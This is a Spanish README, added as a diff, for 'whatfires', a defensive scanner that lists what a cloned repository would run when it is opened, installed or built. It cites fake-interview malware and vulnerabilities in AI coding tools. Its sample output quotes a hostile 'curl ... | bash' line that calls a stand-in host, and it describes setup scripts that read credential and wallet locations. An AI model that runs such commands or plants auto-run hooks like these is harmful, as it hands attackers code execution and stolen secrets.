@@ -1,0 +1,132 @@
+# whatfires
+
+**Mira qué ejecutará un repositorio cuando lo abras, lo instales o lo compiles. Antes de hacerlo.**
+
+![Salida de whatfires en el repositorio de demostración](demo.svg)
+
+Te han enviado una «prueba de programación» de un reclutador, o has clonado un proyecto de un tutorial. Antes de pulsar
+*Confiar* en VS Code, ejecutar `npm install` o iniciar un agente de programación con IA en la carpeta, ejecuta:
+
+```bash
+pip install git+https://github.com/Capacitator/whatfires     # or just run it from a checkout:
+whatfires .                       # python3 -m whatfires /path/to/repo
+```
+
+Enumera cada lugar de la carpeta que puede ejecutar código, **agrupado por cuándo se activa**: cuando
+*abres* la carpeta, cuando *instalas* dependencias, cuando *compilas/pruebas*, cuando haces *commit*.
+Solo lee archivos. Nunca ejecuta, importa ni evalúa nada de la carpeta.
+
+- Python 3.10+, solo biblioteca estándar, sin red, funciona sin conexión.
+- Código de salida para scripts: `whatfires . --fail-on high` devuelve 1 si se encuentra algo alto.
+- `whatfires . --format markdown` para issues y chats de GitHub. Revisa rutas y fragmentos antes de compartir.
+- `--json` (o `--format json`) para herramientas. El texto es el formato predeterminado.
+- `--min medium` oculta las entradas de menor gravedad en texto y Markdown. Los totales siguen contando todos los hallazgos.
+
+## Por qué existe esto
+
+Abrir una carpeta ya no es un acto seguro:
+
+- **Entrevistas de trabajo falsas.** El análisis de Trend Micro de la campaña de entrevistas falsas «Void Dokkaebi» (publicado en abril de 2026) contó 750+
+  repositorios infectados y 500+ archivos de tareas maliciosos de VS Code que se ejecutan al abrir la carpeta
+  ([Trend Micro](https://www.trendmicro.com/en_us/research/26/d/void-dokkaebi-uses-fake-job-interview-lure-to-spread-malware-via-code-repositories.html)).
+  Las cargas útiles a veces estaban ocultas dentro de archivos falsos de fuentes e imágenes.
+- **Herramientas de programación con IA.** Check Point Research mostró que los archivos de proyecto de un repositorio clonado (hooks de `.claude/settings.json`,
+  servidores de `.mcp.json`, una anulación de `ANTHROPIC_BASE_URL`) podían ejecutar comandos o filtrar una clave de API cuando alguien abría la carpeta
+  en Claude Code (CVE-2025-59536 y CVE-2026-21852, además de un aviso sobre hooks; consulta
+  [su análisis](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files/)).
+  Esto ya está corregido, pero «la configuración del repositorio es de confianza» es un patrón que comparten todos los editores y agentes.
+- Además de los clásicos de siempre: `postinstall` de npm, `setup.py`, hooks de git, devcontainers.
+
+Las herramientas existentes en su mayoría escanean *paquetes* de un registro (p. ej., [GuardDog](https://github.com/DataDog/guarddog)).
+`whatfires` mira *la carpeta que acabas de clonar* y responde una pregunta con palabras sencillas: **qué se ejecuta, ¿y cuándo?**
+Más contexto y cómo se eligió la idea: [EVIDENCE.md](EVIDENCE.md).
+
+## Qué aspecto tiene
+
+Salida (abreviada) en el inofensivo repositorio de demostración de [`examples/fake-interview-repo`](../examples/fake-interview-repo)
+(todas las URL allí son `.invalid` o una IP de documentación, y nada de ahí se ejecuta nunca):
+
+```text
+Runs when you OPEN the folder in an editor or AI coding tool
+  HIGH   VS Code task "setup-environment" runs automatically on folder open
+         .vscode/tasks.json:8
+         only the Workspace Trust prompt stands between this and your shell; downloads from the
+         network and pipes it straight into an interpreter
+         > curl -s https://paste.example.invalid/raw/abc123 | bash
+  HIGH   project settings set ANTHROPIC_BASE_URL
+  HIGH   enableAllProjectMcpServers is true
+  MEDIUM Claude Code hook on SessionStart
+
+Runs when you INSTALL dependencies (npm/pip/yarn ...)
+  HIGH   npm script "postinstall" runs during npm install
+         runs scripts/setup.js; scripts/setup.js: reads credential, browser or crypto-wallet locations; ...
+```
+
+Sigue `node setup.js`, `npm run x` y `cd dir && node y` uno o dos pasos hasta los archivos incluidos en el repositorio, de modo que el informe muestra lo que hace el script, no solo que existe.
+
+## Qué comprueba
+
+Tareas y ajustes de VS Code, scripts de ciclo de vida de npm y dependencias de git, `.npmrc`/`.yarnrc.yml`, devcontainers,
+ajustes y hooks de Claude Code, configuraciones MCP (Claude, Cursor, VS Code), archivos de instrucciones para IA (Unicode invisible,
+comentarios ocultos), `.envrc`, hooks de mise, `setup.py`, archivos `.pth`, anulaciones del índice de pip, pre-commit/Husky,
+configuraciones de Cargo, `.gitmodules`, archivos falsos de fuentes/imágenes que en realidad son texto, código oculto tras largas series de espacios,
+y hooks activos u opciones de ejecución dentro de una carpeta `.git` copiada.
+Lista completa con gravedades: [WHAT-IT-CHECKS.md](WHAT-IT-CHECKS.md).
+
+## ¿Cuánto ruido hace?
+
+Lo ejecuté en 168 repositorios de código abierto conocidos que casualmente estaban clonados en una máquina (bibliotecas de Python, herramientas CLI, aplicaciones web):
+
+| hallazgo más grave | repositorios |
+|---|---|
+| **high** | 1 (dos «fuentes» `.woff2` que en realidad son texto guardado de un error 404, un acierto verdadero) |
+| **medium** | 38 (en su mayoría dependencias de git, registros personalizados, configuraciones de devcontainer o hooks) |
+| info o nada | 129 |
+
+Eso es el disco de una persona, no una referencia comparativa, y la lista no está publicada. Cómo se midió está en [NOISE-SAMPLE.md](NOISE-SAMPLE.md). Ejecuta `python3 tools/sample_run.py <your clones>` para medirlo en los tuyos.
+No dice nada sobre cuánto malware real detecta: no descargué ninguno. Las pruebas usan archivos sintéticos
+creados a partir de las *técnicas* de informes públicos, además de pruebas con entradas hostiles (archivos enormes, enlaces simbólicos, códigos de escape, JSON incorrecto).
+Si tienes una muestra segura o un informe con contenidos de archivos, un issue o un PR es muy bienvenido.
+
+## Límites (léelos, por favor)
+
+- Esto es una **lista de comprobación, no un antivirus**. Un resultado limpio no hace que el código sea seguro; significa que nada en los lugares conocidos de
+  ejecución automática parecía incorrecto. El JavaScript ofuscado dentro de archivos fuente normales está en su mayoría fuera de alcance.
+- Un `curl ... | sh` dentro de un script de instalación normal es común, así que los scripts que debes ejecutar a mano solo se notifican
+  cuando parecen estar ocultando o robando algo, no solo descargando.
+- El código desconocido pertenece a una VM o un contenedor, diga lo que diga esta herramienta.
+
+## Úsalo antes de confiar en una carpeta
+
+```bash
+git clone https://example.com/some/repo.git     # cloning alone does not run the repo's code
+python3 /path/to/whatfires/ repo                 # read the report first
+code repo                                       # only then open it in an editor
+```
+
+Como comprobación previa en CI para tu propio repositorio: `whatfires . --fail-on high` (alrededor de una cuarta parte de la muestra anterior tiene al menos un medium, así que empieza con high).
+
+Para silenciar hallazgos que ya conoces, enuméralos en un archivo `.whatfires-ignore` en la parte superior del repositorio, uno `rule:path` por línea,
+y añade `--use-ignore-file`:
+
+```text
+# our own setup script, reviewed
+npm-lifecycle:package.json
+```
+
+`--json` muestra la regla y la ruta de cada hallazgo. Una entrada cubre todos los hallazgos de esa regla en ese archivo, también los nuevos, así que mantén la lista corta.
+El informe siempre dice cuántos hallazgos se ignoraron y qué entradas no coinciden con nada. Sin el flag, el archivo no se usa,
+porque un repositorio en el que no confías podría incluir uno para ocultar cosas.
+Lo mismo se aplica a CI en pull requests de desconocidos: el pull request puede editar el archivo de ignorados, así que revisa los cambios en él.
+
+## Desarrollo
+
+```bash
+python3 -m unittest discover -s tests -v
+python3 tools/render_svg.py examples/fake-interview-repo docs/demo.svg   # regenerate the picture
+```
+
+Consulta [CONTRIBUTING.md](../CONTRIBUTING.md). Los nuevos detectores son la mejor contribución, y los de
+[GOOD-FIRST-ISSUES.md](GOOD-FIRST-ISSUES.md) son un buen lugar para empezar.
+
+Licencia MIT.
